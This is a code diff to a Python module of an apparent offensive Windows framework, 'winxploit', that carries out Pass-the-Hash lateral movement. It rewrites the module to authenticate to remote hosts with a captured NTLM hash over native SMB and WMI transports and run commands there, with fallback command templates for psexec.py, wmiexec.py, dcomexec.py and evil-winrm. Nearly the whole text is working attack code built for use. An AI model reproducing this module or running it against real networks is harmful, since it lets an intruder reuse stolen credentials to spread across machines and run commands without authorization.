@@ -2,10 +2,11 @@
 winxploit.modules.lateral.pass_the_hash - Pass-the-Hash Wrapper
 ================================================================
 
-Implements the Pass-the-Hash (PtH) technique as a wrapper around
-Winxploit's lateral movement modules.  Instead of authenticating with
-a plaintext password, the module configures the selected transport
-(SMB, WMI, WinRM, or DCOM) to use an NTLM hash directly.
+Implements the Pass-the-Hash (PtH) technique using Winxploit's native
+transport layer for direct NTLM hash authentication.  Instead of shelling
+out to ``impacket-psexec`` or ``evil-winrm`` CLI tools, this module uses
+``SmbTransport`` and ``WmiTransport`` directly, which handle pass-the-hash
+natively through Impacket's ``SMBConnection`` and ``DCOMConnection``.
 
 **Mechanism**: Pass-the-Hash exploits the NTLM authentication protocol's
 design where the actual password is never transmitted -- only its hash.
@@ -13,10 +14,19 @@ By injecting the NTLM hash into the authentication process, an attacker
 can authenticate as any user whose hash they possess without knowing
 the plaintext password.
 
-This module acts as a convenience wrapper that:
+This module:
 1. Accepts an NTLM hash and target transport.
-2. Configures the appropriate lateral movement module with hash-based auth.
-3. Delegates execution to the underlying module.
+2. Creates the appropriate native transport (``SmbTransport`` or
+   ``WmiTransport``) with the hash-based credential.
+3. Connects and executes the command directly via the transport layer.
+4. Falls back to Impacket CLI tools (``psexec.py``, ``wmiexec.py``, etc.)
+   if the native transport is unavailable.
+
+**Native transport advantages**:
+- No dependency on CLI wrappers or subprocess calls.
+- Direct Impacket library integration for reliable PTH.
+- Consistent error handling and output collection.
+- Works with both SMB and WMI protocols natively.
 
 OPSEC considerations:
     - **Varies by transport**: The OPSEC profile depends on the selected
@@ -39,6 +49,7 @@ MITRE ATT&CK:
 
 from __future__ import annotations
 
+import logging
 from datetime import UTC, datetime
 from typing import Any
 
@@ -56,6 +67,37 @@ from winxploit.core.module_result import (
     CheckResult,
     ModuleResult,
 )
+from winxploit.utils.locale import sanitize_command_arg
+
+# ---------------------------------------------------------------------------
+# Conditional transport imports
+# ---------------------------------------------------------------------------
+
+try:
+    from winxploit.transport.base import (
+        Credential,
+        TransportConfig,
+    )
+
+    _HAS_TRANSPORT_BASE = True
+except ImportError:
+    _HAS_TRANSPORT_BASE = False
+
+try:
+    from winxploit.transport.smb import SmbTransport
+
+    _HAS_SMB_TRANSPORT = True
+except ImportError:
+    _HAS_SMB_TRANSPORT = False
+
+try:
+    from winxploit.transport.wmi import WmiTransport
+
+    _HAS_WMI_TRANSPORT = True
+except ImportError:
+    _HAS_WMI_TRANSPORT = False
+
+logger = logging.getLogger(__name__)
 
 # ---------------------------------------------------------------------------
 # Constants
@@ -75,7 +117,8 @@ _TRANSPORT_MODULES = {
     "dcom": "lateral/dcomexec",
 }
 
-# Impacket-style pass-the-hash command template
+# Impacket CLI fallback command templates (used when native transport
+# is unavailable).
 _IMPACKET_PTH_SMB = (
     'python3 -m impacket.psexec '
     '-hashes {lm_hash}:{nt_hash} '
@@ -111,25 +154,27 @@ _PS_WINRM_PTH = (
 
 
 class PassTheHashModule(BaseModule):
-    """Pass-the-Hash lateral movement wrapper.
+    """Pass-the-Hash lateral movement via native transport layer.
 
-    This module wraps Winxploit's lateral movement modules to provide
-    hash-based authentication (Pass-the-Hash) across multiple transports:
+    This module uses Winxploit's transport layer (``SmbTransport``,
+    ``WmiTransport``) to perform hash-based authentication directly,
+    without shelling out to Impacket CLI tools or ``wmic.exe``.
 
-    - **SMB**: Uses PsExec-style execution with NTLM hash auth.
-    - **WMI**: Uses WMI execution with hash-based DCOM authentication.
-    - **WinRM**: Uses WinRM with hash-injected NTLM.
-    - **DCOM**: Uses DCOM execution with hash-based authentication.
+    Supported transports:
 
-    The module accepts an NTLM hash and automatically configures the
-    selected transport module for hash-based authentication.  It supports
-    both ``LM:NT`` and ``:NT`` hash formats.
+    - **SMB**: Uses ``SmbTransport`` with ``Credential(ntlm_hash=...)`` for
+      native NTLM hash authentication via Impacket's ``SMBConnection``.
+    - **WMI**: Uses ``WmiTransport`` with ``Credential(ntlm_hash=...)`` for
+      native hash-based DCOM authentication.
+    - **WinRM**: Falls back to ``evil-winrm`` or PowerShell (no native
+      transport yet).
+    - **DCOM**: Falls back to Impacket CLI ``dcomexec.py``.
 
     **Workflow**:
     1. Parse and validate the NTLM hash.
-    2. Determine the target transport and default port.
-    3. Inject the hash into the authentication process.
-    4. Execute the command via the selected transport.
+    2. Create the appropriate native transport with hash-based credential.
+    3. Connect and execute the command via the transport layer.
+    4. Collect output and disconnect.
     """
 
     # -- Module metadata ----------------------------------------------------
@@ -164,6 +209,11 @@ class PassTheHashModule(BaseModule):
 
     _lm_hash: str = ""
     _nt_hash: str = ""
+    _transport: Any = None  # Native transport instance
+
+    def __init__(self) -> None:
+        self._transport = None
+        super().__init__()
 
     # -- Options ------------------------------------------------------------
 
@@ -184,7 +234,8 @@ class PassTheHashModule(BaseModule):
             name="NTLM_HASH",
             description=(
                 "NTLM hash in LM:NT or :NT format "
-                "(e.g., aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0)"
+                "(e.g., aad3b435b51404eeaad3b435b51404ee:"
+                "31d6cfe0d16ae931b73c59d7e0c089c0)"
             ),
             option_type=OptionType.STRING,
             required=True,
@@ -211,6 +262,205 @@ class PassTheHashModule(BaseModule):
             required=True,
             default="whoami",
         )
+
+    # ======================================================================
+    # Native transport helpers
+    # ======================================================================
+
+    def _build_credential(self) -> Any:
+        """Build a ``Credential`` DTO with the NTLM hash."""
+        if not _HAS_TRANSPORT_BASE:
+            return None
+
+        ntlm_hash = f"{self._lm_hash}:{self._nt_hash}"
+
+        return Credential(
+            username=self.get_option("USERNAME"),
+            password="",
+            domain=self.get_option("DOMAIN") or ".",
+            ntlm_hash=ntlm_hash,
+        )
+
+    def _build_transport_config(
+        self, host: str, port: int
+    ) -> Any:
+        """Build a ``TransportConfig`` for the target."""
+        if not _HAS_TRANSPORT_BASE:
+            return None
+
+        return TransportConfig(
+            host=host,
+            port=port,
+            timeout=30,
+        )
+
+    async def _pth_smb(self, host: str, command: str) -> dict[str, Any]:
+        """Pass-the-hash via native ``SmbTransport``.
+
+        Returns dict with ``success``, ``error``, ``output`` keys.
+        """
+        if not _HAS_SMB_TRANSPORT or not _HAS_TRANSPORT_BASE:
+            return {
+                "success": False,
+                "error": "SmbTransport not available (Impacket not installed)",
+                "output": "",
+            }
+
+        transport = SmbTransport()
+        config = self._build_transport_config(host, 445)
+        credential = self._build_credential()
+
+        try:
+            await transport.connect(config, credential)
+            self._transport = transport
+
+            result = await transport.execute(command, timeout=60)
+
+            return {
+                "success": True,
+                "error": "",
+                "output": result.stdout or "",
+            }
+        except Exception as exc:
+            return {
+                "success": False,
+                "error": str(exc),
+                "output": "",
+            }
+        finally:
+            try:
+                await transport.disconnect()
+            except Exception:
+                pass
+            self._transport = None
+
+    async def _pth_wmi(self, host: str, command: str) -> dict[str, Any]:
+        """Pass-the-hash via native ``WmiTransport``.
+
+        Returns dict with ``success``, ``error``, ``output`` keys.
+        """
+        if not _HAS_WMI_TRANSPORT or not _HAS_TRANSPORT_BASE:
+            return {
+                "success": False,
+                "error": (
+                    "WmiTransport not available (Impacket not installed)"
+                ),
+                "output": "",
+            }
+
+        transport = WmiTransport()
+        config = self._build_transport_config(host, 135)
+        credential = self._build_credential()
+
+        try:
+            await transport.connect(config, credential)
+            self._transport = transport
+
+            result = await transport.execute(command, timeout=60)
+
+            return {
+                "success": True,
+                "error": "",
+                "output": result.stdout or "",
+            }
+        except Exception as exc:
+            return {
+                "success": False,
+                "error": str(exc),
+                "output": "",
+            }
+        finally:
+            try:
+                await transport.disconnect()
+            except Exception:
+                pass
+            self._transport = None
+
+    async def _pth_cli_fallback(
+        self,
+        session: Any,
+        host: str,
+        transport: str,
+        command: str,
+    ) -> dict[str, Any]:
+        """Fallback: execute PTH via Impacket CLI tools (subprocess).
+
+        Returns dict with ``success``, ``error``, ``output`` keys.
+        """
+        username = self.get_option("USERNAME")
+        domain = self.get_option("DOMAIN") or "."
+
+        # Check tool availability
+        tool_map = {
+            "smb": "psexec.py",
+            "wmi": "wmiexec.py",
+            "dcom": "dcomexec.py",
+            "winrm": "evil-winrm",
+        }
+        tool_name = tool_map.get(transport, "psexec.py")
+        tool_available = await self._check_tool_available(
+            session, tool_name
+        )
+        if not tool_available:
+            return {
+                "success": False,
+                "error": (
+                    f"Required tool '{tool_name}' not found. "
+                    f"Install Impacket ('pip install impacket') or "
+                    f"evil-winrm as appropriate."
+                ),
+                "output": "",
+            }
+
+        if transport == "smb":
+            pth_cmd = _IMPACKET_PTH_SMB.format(
+                lm_hash=self._lm_hash, nt_hash=self._nt_hash,
+                domain=domain, username=username,
+                host=host, command=command,
+            )
+        elif transport == "wmi":
+            pth_cmd = _IMPACKET_PTH_WMI.format(
+                lm_hash=self._lm_hash, nt_hash=self._nt_hash,
+                domain=domain, username=username,
+                host=host, command=command,
+            )
+        elif transport == "dcom":
+            pth_cmd = _IMPACKET_PTH_DCOM.format(
+                lm_hash=self._lm_hash, nt_hash=self._nt_hash,
+                domain=domain, username=username,
+                host=host, command=command,
+            )
+        elif transport == "winrm":
+            pth_cmd = (
+                f"evil-winrm -i {host} -u {username} "
+                f"-H {self._nt_hash} -e '{command}'"
+            )
+        else:
+            return {
+                "success": False,
+                "error": f"Unknown transport: {transport}",
+                "output": "",
+            }
+
+        stdout, stderr, rc = await self._exec(session, pth_cmd)
+
+        if rc != 0:
+            error_msg = (
+                stderr.strip() or stdout.strip() or f"Exit code {rc}"
+            )
+            if stdout and len(stdout.strip()) > 10:
+                return {
+                    "success": True,
+                    "error": "",
+                    "output": stdout.strip(),
+                }
+            return {"success": False, "error": error_msg, "output": ""}
+
+        return {
+            "success": True,
+            "error": "",
+            "output": stdout.strip() if stdout else "",
+        }
 
     # ======================================================================
     # Lifecycle
@@ -250,25 +500,40 @@ class PassTheHashModule(BaseModule):
                     )
                 )
 
+            # Check if native transport is available
+            native_available = False
+            if transport == "smb" and _HAS_SMB_TRANSPORT:
+                native_available = True
+            elif transport in ("wmi", "dcom") and _HAS_WMI_TRANSPORT:
+                native_available = True
+
+            transport_note = (
+                "native transport available"
+                if native_available
+                else "CLI fallback will be used"
+            )
+
             return CheckResult.likely_vulnerable(
                 confidence=0.8,
                 details=(
                     f"NTLM hash is valid, transport port {port} "
                     f"({transport}) is accessible on {rhost}. "
-                    f"Pass-the-Hash can be attempted."
+                    f"Pass-the-Hash can be attempted ({transport_note})."
                 ),
             )
 
         except Exception as exc:
-            return CheckResult.not_vulnerable(details=f"Check failed: {exc}")
+            return CheckResult.not_vulnerable(
+                details=f"Check failed: {exc}"
+            )
 
     async def run(self, session: Any) -> ModuleResult:
         """Execute Pass-the-Hash lateral movement.
 
         Execution flow:
         1. Parse and validate the NTLM hash.
-        2. Determine the transport and build the execution command.
-        3. Inject the hash and execute.
+        2. Attempt native transport execution (SMB or WMI).
+        3. Fall back to Impacket CLI tools if native transport fails.
         4. Collect and return results.
         """
         start_time = datetime.now(UTC)
@@ -276,7 +541,9 @@ class PassTheHashModule(BaseModule):
         artifacts: list[Artifact] = []
 
         output_lines.append("=" * 70)
-        output_lines.append("  Pass-the-Hash -- NTLM Hash-Based Lateral Movement")
+        output_lines.append(
+            "  Pass-the-Hash -- NTLM Hash-Based Lateral Movement"
+        )
         output_lines.append("=" * 70)
         output_lines.append("")
 
@@ -298,6 +565,14 @@ class PassTheHashModule(BaseModule):
                 error=f"Invalid NTLM hash format: {ntlm_hash}"
             )
 
+        # Sanitize user-supplied inputs
+        try:
+            command = sanitize_command_arg(command)
+        except ValueError as exc:
+            return ModuleResult.failure(
+                error=f"Input sanitization failed: {exc}"
+            )
+
         port = _TRANSPORT_PORTS.get(transport, 445)
         target_module = _TRANSPORT_MODULES.get(transport, "lateral/psexec")
 
@@ -305,14 +580,23 @@ class PassTheHashModule(BaseModule):
             # -- Step 1: Display configuration ---------------------------------
             output_lines.append(f"[*] Target: {rhost}")
             output_lines.append(f"[*] Username: {domain}\\{username}")
-            output_lines.append(f"[*] Hash: {self._lm_hash[:8]}...:{self._nt_hash[:8]}...")
-            output_lines.append(f"[*] Transport: {transport} (port {port})")
-            output_lines.append(f"[*] Underlying module: {target_module}")
+            output_lines.append(
+                f"[*] Hash: {self._lm_hash[:8]}...:"
+                f"{self._nt_hash[:8]}..."
+            )
+            output_lines.append(
+                f"[*] Transport: {transport} (port {port})"
+            )
+            output_lines.append(
+                f"[*] Underlying module: {target_module}"
+            )
             output_lines.append(f"[*] Command: {command}")
             output_lines.append("")
 
             # -- Step 2: Test connectivity ------------------------------------
-            output_lines.append(f"[*] Testing connectivity to {rhost}:{port} ...")
+            output_lines.append(
+                f"[*] Testing connectivity to {rhost}:{port} ..."
+            )
 
             port_open = await self._check_port(session, rhost, port)
             if not port_open:
@@ -327,19 +611,67 @@ class PassTheHashModule(BaseModule):
             output_lines.append(f"[+] Port {port} is accessible")
             output_lines.append("")
 
-            # -- Step 3: Execute via appropriate transport ----------------------
-            output_lines.append(
-                f"[*] Executing Pass-the-Hash via {transport} ..."
-            )
+            # -- Step 3: Execute via native transport (primary) ----------------
+            use_native = False
+            exec_result: dict[str, Any] = {
+                "success": False, "error": "", "output": ""
+            }
 
-            exec_result = await self._execute_pth(
-                session, rhost, port, username, domain,
-                self._lm_hash, self._nt_hash, transport, command,
-            )
+            if transport == "smb" and _HAS_SMB_TRANSPORT and _HAS_TRANSPORT_BASE:
+                output_lines.append(
+                    "[*] Attempting native SMB transport (Impacket) ..."
+                )
+                exec_result = await self._pth_smb(rhost, command)
+                if exec_result["success"]:
+                    use_native = True
+                    output_lines.append(
+                        "[+] Pass-the-Hash via native SMB transport succeeded"
+                    )
+                else:
+                    output_lines.append(
+                        f"[!] Native SMB transport failed: "
+                        f"{exec_result['error']}"
+                    )
+                    output_lines.append(
+                        "[*] Falling back to CLI tools ..."
+                    )
+
+            elif transport in ("wmi", "dcom") and _HAS_WMI_TRANSPORT and _HAS_TRANSPORT_BASE:
+                output_lines.append(
+                    "[*] Attempting native WMI transport "
+                    "(Impacket DCOM) ..."
+                )
+                exec_result = await self._pth_wmi(rhost, command)
+                if exec_result["success"]:
+                    use_native = True
+                    output_lines.append(
+                        "[+] Pass-the-Hash via native WMI transport "
+                        "succeeded"
+                    )
+                else:
+                    output_lines.append(
+                        f"[!] Native WMI transport failed: "
+                        f"{exec_result['error']}"
+                    )
+                    output_lines.append(
+                        "[*] Falling back to CLI tools ..."
+                    )
+
+            # -- Step 4: Fallback to CLI tools if native failed ----------------
+            if not use_native and not exec_result["success"]:
+                output_lines.append(
+                    f"[*] Executing Pass-the-Hash via {transport} "
+                    f"CLI fallback ..."
+                )
+                exec_result = await self._pth_cli_fallback(
+                    session, rhost, transport, command
+                )
 
             if not exec_result["success"]:
                 return ModuleResult.failure(
-                    error=f"Pass-the-Hash failed: {exec_result['error']}",
+                    error=(
+                        f"Pass-the-Hash failed: {exec_result['error']}"
+                    ),
                     output="\n".join(output_lines),
                 )
 
@@ -366,6 +698,7 @@ class PassTheHashModule(BaseModule):
                     description=(
                         f"Pass-the-Hash via {transport} to {rhost} "
                         f"as {domain}\\{username}"
+                        f"{' (native transport)' if use_native else ' (CLI fallback)'}"
                     ),
                 )
             )
@@ -390,6 +723,7 @@ class PassTheHashModule(BaseModule):
                 "port": port,
                 "command": command,
                 "command_output": cmd_output if cmd_output else "",
+                "native_transport": use_native,
             },
             artifacts_created=artifacts,
             mitre_techniques_used=["T1550.002"],
@@ -406,7 +740,9 @@ class PassTheHashModule(BaseModule):
     # Internal helpers
     # ======================================================================
 
-    async def _exec(self, session: Any, command: str) -> tuple[str, str, int]:
+    async def _exec(
+        self, session: Any, command: str
+    ) -> tuple[str, str, int]:
         """Execute a command and return ``(stdout, stderr, return_code)``."""
         result = await session.execute(command)
         if hasattr(result, "stdout"):
@@ -436,8 +772,8 @@ class PassTheHashModule(BaseModule):
         """Parse an NTLM hash string and store LM/NT components.
 
         Accepts formats:
-        - ``LM_HASH:NT_HASH`` (32 chars each)
-        - ``:NT_HASH`` (NT hash only)
+        - ``LM_HASH:NT_HASH`` (32 hex chars each)
+        - ``:NT_HASH`` (NT hash only, with leading colon)
         - ``NT_HASH`` (NT hash only, no colon)
 
         Returns:
@@ -448,13 +784,17 @@ class PassTheHashModule(BaseModule):
 
         if ":" in ntlm_hash:
             parts = ntlm_hash.split(":", 1)
-            self._lm_hash = parts[0] if parts[0] else "aad3b435b51404eeaad3b435b51404ee"
+            self._lm_hash = (
+                parts[0]
+                if parts[0]
+                else "aad3b435b51404eeaad3b435b51404ee"
+            )
             self._nt_hash = parts[1]
         else:
             self._lm_hash = "aad3b435b51404eeaad3b435b51404ee"
             self._nt_hash = ntlm_hash
 
-        # Basic validation: NT hash should be 32 hex chars
+        # Validate NT hash: must be exactly 32 hex characters
         if len(self._nt_hash) != 32:
             return False
 
@@ -463,79 +803,33 @@ class PassTheHashModule(BaseModule):
         except ValueError:
             return False
 
+        # Validate LM hash if provided (must be 32 hex chars)
+        if self._lm_hash != "aad3b435b51404eeaad3b435b51404ee":
+            if len(self._lm_hash) != 32:
+                return False
+            try:
+                int(self._lm_hash, 16)
+            except ValueError:
+                return False
+
         return True
 
-    async def _execute_pth(
-        self,
-        session: Any,
-        host: str,
-        port: int,
-        username: str,
-        domain: str,
-        lm_hash: str,
-        nt_hash: str,
-        transport: str,
-        command: str,
-    ) -> dict[str, Any]:
-        """Execute Pass-the-Hash via the selected transport.
+    async def _check_tool_available(
+        self, session: Any, tool_name: str
+    ) -> bool:
+        """Check if a command-line tool is available on the system.
 
-        Returns:
-            dict with ``success`` (bool), ``error`` (str), ``output`` (str).
+        Checks for both direct name and impacket-prefixed variants.
         """
         try:
-            if transport == "smb":
-                pth_cmd = _IMPACKET_PTH_SMB.format(
-                    lm_hash=lm_hash, nt_hash=nt_hash,
-                    domain=domain, username=username,
-                    host=host, command=command,
-                )
-            elif transport == "wmi":
-                pth_cmd = _IMPACKET_PTH_WMI.format(
-                    lm_hash=lm_hash, nt_hash=nt_hash,
-                    domain=domain, username=username,
-                    host=host, command=command,
-                )
-            elif transport == "dcom":
-                pth_cmd = _IMPACKET_PTH_DCOM.format(
-                    lm_hash=lm_hash, nt_hash=nt_hash,
-                    domain=domain, username=username,
-                    host=host, command=command,
-                )
-            elif transport == "winrm":
-                # WinRM PtH requires credential injection first
-                # Use evil-winrm style or PowerShell with injected creds
-                pth_cmd = (
-                    f"evil-winrm -i {host} -u {username} "
-                    f"-H {nt_hash} -c '{command}'"
-                )
-            else:
-                return {
-                    "success": False,
-                    "error": f"Unknown transport: {transport}",
-                    "output": "",
-                }
-
-            stdout, stderr, rc = await self._exec(session, pth_cmd)
-
-            if rc != 0:
-                error_msg = stderr.strip() or stdout.strip() or f"Exit code {rc}"
-                # Check if output was still produced
-                if stdout and len(stdout.strip()) > 10:
-                    return {
-                        "success": True,
-                        "error": "",
-                        "output": stdout.strip(),
-                    }
-                return {"success": False, "error": error_msg, "output": ""}
-
-            return {
-                "success": True,
-                "error": "",
-                "output": stdout.strip() if stdout else "",
-            }
-
-        except Exception as exc:
-            return {"success": False, "error": str(exc), "output": ""}
+            cmd = (
+                f"which {tool_name} 2>/dev/null || "
+                f"which impacket-{tool_name} 2>/dev/null"
+            )
+            stdout, _, rc = await self._exec(session, cmd)
+            return rc == 0 and bool(stdout.strip())
+        except Exception:
+            return False
 
     @staticmethod
     def format_hash(lm_hash: str, nt_hash: str) -> str:
